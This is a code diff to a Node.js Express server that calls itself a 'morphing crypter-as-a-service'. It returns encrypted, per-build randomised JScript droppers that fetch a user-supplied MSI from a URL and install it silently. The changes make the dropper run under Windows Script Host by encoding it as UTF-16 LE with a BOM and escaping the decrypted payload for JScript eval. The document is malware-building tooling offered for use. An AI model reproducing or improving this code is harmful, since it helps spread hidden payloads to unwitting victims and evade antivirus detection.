@@ -1,6 +1,5 @@
 // server.js — morphing crypter-as-a-service, Node 18+, Express 4
-// Routes: GET / (landing), POST /api/generate (returns ~1.1MB packed dropper)
-// Env: PORT (Railway injects)
+// Outputs UTF-16 LE with BOM so Windows Script Host (cscript/wscript) compiles cleanly.
 
 const express = require("express");
 const crypto = require("crypto");
@@ -56,13 +55,18 @@ function resolveInstallArgs(silent, customArgs) {
     return silent ? "/qn /norestart REBOOT=ReallySuppress" : "/passive /norestart";
 }
 
+// Escape non-ASCII characters so the decrypted JSON stays pure ASCII for JScript eval
+function asciiJson(obj) {
+    return JSON.stringify(obj).replace(/[\u0080-\uffff]/g, c => "\\u" + c.charCodeAt(0).toString(16).padStart(4, "0"));
+}
+
 function buildDropper(msiUrl, args) {
     const buildSalt = crypto.randomBytes(16).toString("hex");
     const rng = makeRng(buildSalt);
 
     const key = crypto.randomBytes(32);
     const iv = crypto.randomBytes(16);
-    const payload = JSON.stringify({ msi_url: msiUrl, args: args || "/qn /norestart REBOOT=ReallySuppress" });
+    const payload = asciiJson({ msi_url: msiUrl, args: args || "/qn /norestart REBOOT=ReallySuppress" });
     const cipher = crypto.createCipheriv("aes-256-cbc", key, iv);
     const enc = Buffer.concat([cipher.update(payload, "utf8"), cipher.final()]);
     const P = enc.toString("base64");
@@ -190,17 +194,22 @@ app.post("/api/generate", (req, res) => {
     }
     if (msi_url.length > 2048) return res.status(400).json({ error: "msi_url too long" });
 
-    const isSilent = silent !== false; // default true when omitted
+    const isSilent = silent !== false;
     const safeArgs = resolveInstallArgs(isSilent, args);
     const safeName = sanitizeFilename(filename);
     const js = buildDropper(msi_url, safeArgs);
 
-    res.setHeader("Content-Type", "text/plain; charset=utf-8");
+    // Convert to UTF-16 LE with BOM (FF FE) — WSH native encoding, zero BOM confusion
+    const utf16le = Buffer.from(js, "utf16le");
+    const bom = Buffer.from([0xFF, 0xFE]);
+    const payloadBuf = Buffer.concat([bom, utf16le]);
+
+    res.setHeader("Content-Type", "application/octet-stream");
     res.setHeader("Content-Disposition", `attachment; filename="${safeName}"`);
     res.setHeader("X-Filename", safeName);
     res.setHeader("Access-Control-Expose-Headers", "X-Filename");
     res.setHeader("X-Content-Type-Options", "nosniff");
-    res.send(js);
+    res.send(payloadBuf);
 });
 
 app.listen(PORT, "0.0.0.0", () => {
